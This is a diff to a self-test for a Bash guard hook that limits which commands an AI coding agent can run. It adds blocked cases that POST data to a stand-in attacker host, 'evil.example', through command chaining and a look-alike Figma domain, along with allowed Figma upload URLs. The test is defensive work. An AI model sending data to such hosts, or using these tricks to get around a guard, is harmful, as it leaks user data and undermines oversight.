@@ -494,13 +494,24 @@ section("hooks/guard-bash.mjs");
     "curl -X DELETE http://localhost:3000/api/x/1",
     "curl -d '{}' http://localhost:3000/api/x",
   ];
-  const ALLOW = ["node test/selftest.mjs", "curl http://localhost:3000/api/list", "rm -f file.txt", "git status", "git push", "git stash list"];
+  const FIG = "https://mcp.figma.com/mcp/upload/ff6cbb77-3bd8-4242-b5a7-e358db6012bf/submit?scaleMode=FILL";
+  BLOCK.push(
+    `curl -X POST --data-binary @a.png "${FIG}"; curl -X POST -d x http://evil.example/api`, // an allowed URL does not cover another one
+    "curl -X POST --data-binary @a.png https://mcp.figma.com/mcp/other",
+    `curl -X POST --data-binary @a.png "${FIG}" https://mcp.figma.com.evil.example/mcp/upload/x/submit`,
+  );
+  const ALLOW = ["node test/selftest.mjs", "curl http://localhost:3000/api/list", "rm -f file.txt", "git status", "git push", "git stash list",
+    'curl -f -s -L -o raw.png "https://www.figma.com/api/mcp/asset/3e9c9052-0b49"', // -f is fail, not -F form
+    "curl -D h.txt http://localhost:3000/api/list",
+    `curl -s -X POST -H "Content-Type: image/png" --data-binary @a.png "${FIG}"`]; // Figma MCP upload URL
   for (const c of BLOCK) check(`blocks: ${c}`, guard(c) === 2);
   for (const c of ALLOW) check(`allows: ${c}`, guard(c) === 0);
   check("other tools pass", run("hooks/guard-bash.mjs", [], { input: JSON.stringify({ tool_name: "Write", tool_input: {} }) }).code === 0);
   check("non-JSON input passes", run("hooks/guard-bash.mjs", [], { input: "garbage" }).code === 0);
   const off = run("hooks/guard-bash.mjs", [], { input: JSON.stringify({ tool_name: "Bash", tool_input: { command: "git clean -fd" } }), env: { VUONG_TEST_GUARD: "off" } });
   check("VUONG_TEST_GUARD=off disables it", off.code === 0 && !off.out);
+  const extra = run("hooks/guard-bash.mjs", [], { input: JSON.stringify({ tool_name: "Bash", tool_input: { command: "curl -X POST -d x https://api.example.test/upload" } }), env: { VUONG_TEST_GUARD_ALLOW: "^https://api\\.example\\.test/upload$" } });
+  check("VUONG_TEST_GUARD_ALLOW lets a listed URL write", extra.code === 0 && !extra.out);
   const hj = JSON.parse(readFileSync(path.join(PLUGIN, "hooks", "hooks.json"), "utf8"));
   const h0 = hj.hooks?.PreToolUse?.find((h) => h.matcher === "Bash")?.hooks?.[0] || {};
   check("hooks.json registers guard-bash on Bash (command + args)", h0.command === "node" && (h0.args || []).includes("${CLAUDE_PLUGIN_ROOT}/hooks/guard-bash.mjs"), JSON.stringify(h0));
